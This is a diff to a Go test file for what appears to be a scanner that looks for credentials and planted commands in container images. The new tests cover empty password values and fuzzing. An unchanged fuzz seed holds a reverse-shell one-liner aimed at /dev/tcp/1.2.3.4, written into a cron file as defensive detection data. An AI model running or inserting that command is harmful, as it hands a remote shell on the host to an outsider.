@@ -221,6 +221,30 @@ func TestManyOfOneKindInAFileAreSaidAFewTimes(t *testing.T) {
 	}
 }
 
+// A variable that is named like a password and set to nothing is common in
+// images: the value is given when the container starts. It once stopped the
+// scan.
+func TestAnEmptyValueIsNotACredential(t *testing.T) {
+	for _, v := range []string{"", " ", "x"} {
+		if hits := Value("the image's environment", "DB_PASSWORD", v); len(hits) != 0 {
+			t.Errorf("%q: %+v", v, hits)
+		}
+	}
+}
+
+func FuzzValue(f *testing.F) {
+	f.Add("DB_PASSWORD", "")
+	f.Add("TOKEN", "Bearer abc")
+	f.Add("", "postgres://a:b@c")
+	f.Fuzz(func(t *testing.T, name, value string) {
+		for _, h := range Value("somewhere", name, value) {
+			if len(h.Name) > 80 || h.Path != "somewhere" {
+				t.Fatalf("%+v", h)
+			}
+		}
+	})
+}
+
 func FuzzScan(f *testing.F) {
 	f.Add("app/.env", []byte("PASSWORD=x\n"))
 	f.Add("etc/cron.d/a", []byte("bash -i >& /dev/tcp/1.2.3.4/1 0>&1"))
